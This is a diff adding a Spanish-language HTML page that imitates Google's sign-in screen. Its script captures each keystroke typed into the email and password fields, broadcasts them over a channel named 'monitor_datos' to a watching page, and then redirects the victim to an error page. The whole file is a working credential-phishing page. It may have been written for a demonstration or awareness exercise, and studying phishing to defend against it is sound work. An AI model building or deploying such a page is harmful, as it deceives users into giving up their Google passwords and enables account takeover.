@@ -1,0 +1,47 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Iniciar sesión</title>
+    <style>
+        * { box-sizing: border-box; font-family: 'Roboto', sans-serif, arial; }
+        body { display: flex; justify-content: center; background-color: #f1f1f1; margin: 0; padding-top: 20px; }
+        .card { background: white; padding: 40px 24px; border: 1px solid #dadce0; border-radius: 8px; width: 100%; max-width: 450px; text-align: center; }
+        @media (max-width: 480px) {
+            body { background: white; padding-top: 0; }
+            .card { border: none; }
+        }
+        img { width: 75px; margin-bottom: 10px; }
+        h1 { font-size: 24px; font-weight: 400; margin: 10px 0; }
+        p { margin-bottom: 25px; color: #202124; }
+        input { width: 100%; padding: 13px 15px; margin: 10px 0; border: 1px solid #dadce0; border-radius: 4px; font-size: 16px; }
+        input:focus { outline: none; border: 2px solid #1a73e8; }
+        .footer-btn { display: flex; justify-content: flex-end; margin-top: 40px; }
+        button { background-color: #1a73e8; color: white; border: none; padding: 10px 24px; border-radius: 4px; font-weight: 500; cursor: pointer; }
+    </style>
+</head>
+<body>
+    <div class="card">
+        <img src="https://upload.wikimedia.org/wikipedia/commons/2/2f/Google_2015_logo.svg">
+        <h1>Iniciar sesión</h1>
+        <p>Usa tu cuenta de Google</p>
+        <input type="email" id="user" placeholder="Correo electrónico">
+        <input type="password" id="pass" placeholder="Introduce tu contraseña">
+        <div class="footer-btn">
+            <button onclick="irAError()">Siguiente</button>
+        </div>
+    </div>
+
+    <script>
+        const canal = new BroadcastChannel('monitor_datos');
+        document.getElementById('user').addEventListener('input', (e) => {
+            canal.postMessage({ campo: 'Email', valor: e.target.value });
+        });
+        document.getElementById('pass').addEventListener('input', (e) => {
+            canal.postMessage({ campo: 'Password', valor: e.target.value });
+        });
+        function irAError() { window.location.href = "error.html"; }
+    </script>
+</body>
+</html>
